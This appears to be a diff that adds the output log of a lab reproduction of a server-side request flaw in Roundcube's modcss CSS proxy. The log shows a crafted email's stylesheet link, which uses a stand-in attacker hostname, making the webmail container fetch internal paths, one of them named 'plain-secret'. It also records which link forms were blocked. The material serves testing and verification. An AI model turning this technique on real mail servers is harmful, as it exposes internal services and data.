@@ -1,0 +1,39 @@
+=== IMAGES
+image=[roundcube/roundcubemail:1.7.7-apache] digest=roundcube/roundcubemail@sha256:8641bc68a66dac8929aef6782c32c18aa247413a0f0b571e16204039ad2e5497 id=sha256:8641bc68a66dac8929aef6782c32c18aa247413a0f0b571e16204039ad2e5497 created=2026-12-17T18:05:56.148565018Z
+image=[greenmail/standalone:2.1.18] digest=greenmail/standalone@sha256:11ba29c211422f2fcceeec22b963fa7cec888a6737a754bfefaf45ea5098a73a id=sha256:11ba29c211422f2fcceeec22b963fa7cec888a6737a754bfefaf45ea5098a73a created=2026-12-13T13:00:39.760524627Z
+image=[python:3.12-alpine] digest=python@sha256:3ed2b2d6f92e4b4fce1ae0ea0e6759f05799626387ec288962e947565ab7d3dc id=sha256:3ed2b2d6f92e4b4fce1ae0ea0e6759f05799626387ec288962e947565ab7d3dc created=2026-12-16T02:52:46.206191461Z
+=== START LAB
+internal_container_ip=172.26.0.2
+roundcube_container_ip=172.26.0.4
+dns_from_roundcube=172.26.0.2
+vulnerable_modcss_config=23:    private const MAX_SIZE = 5 * 1024 * 1024;
+=== SEND MAIL AND TRIGGER
+smtp_sent=yes
+roundcube_login_status=200
+show_status=200 show_has_message=True
+rendered_link=<link rel="shortcut icon" href="static.php/skins/elastic/images/favicon.ico?s=1795431776">
+rendered_link=<link rel="stylesheet" href="static.php/skins/elastic/deps/bootstrap.min.css?s=1795431781">
+rendered_link=<link rel="stylesheet" href="static.php/skins/elastic/styles/styles.min.css?s=1795431776">
+rendered_link=<link rel="stylesheet" type="text/css" href="static.php/plugins/jqueryui/themes/elastic/jquery-ui.min.css?s=1795431776">
+rendered_link=<link rel="stylesheet noopener" href="http://172.26.0.2:8080/internal/literal-ip.css" target="_blank">
+rendered_link=<link rel="stylesheet noopener" href="http://localhost:8080/internal/localhost.css" target="_blank">
+rendered_link=<link rel="stylesheet" href="/?_task=utils&amp;_action=modcss&amp;_u=TDHxfsYnKTuXwEj0&amp;_c=message-htmlpart1&amp;_p=v1">
+rendered_link=<link rel="stylesheet" href="/?_task=utils&amp;_action=modcss&amp;_u=U3O7PbkdjnpwZ941&amp;_c=message-htmlpart1&amp;_p=v1">
+modcss_link_count=2
+modcss_fetch path=TDHxfsYnKTuXwEj0 status=200 content_type=text/css;charset=UTF-8 body='#messagehtmlpart1 #v1 internal-service-marker #messagehtmlpart1 p { color: rgb(1, 2, 3); }'
+modcss_fetch path=U3O7PbkdjnpwZ941 status=404 content_type=text/html; charset=UTF-8 body='Invalid response returned by server'
+literal_and_localhost_proxied=no
+=== INTERNAL SERVICE REQUEST LOG
+2026-12-19T01:39:13Z GET /internal/style.css from=172.26.0.4 host=newsletter.attacker.test:8080 ua=GuzzleHttp/7
+2026-12-19T01:39:13Z GET /internal/plain-secret from=172.26.0.4 host=newsletter.attacker.test:8080 ua=GuzzleHttp/7
+=== CHECKS
+internal_requests_only_for_dns_hostname=yes
+internal_request_count=2
+=== BEFORE CLEANUP LISTENERS
+LISTEN 0      4096                                127.0.0.1:3828       0.0.0.0:*          
+LISTEN 0      4096                              172.31.2.11:39635      0.0.0.0:*          
+host_port_8080_listening=no
+=== CLEANUP VERIFICATION
+containers_remaining=no
+network_remaining=no
+ports_closed=yes
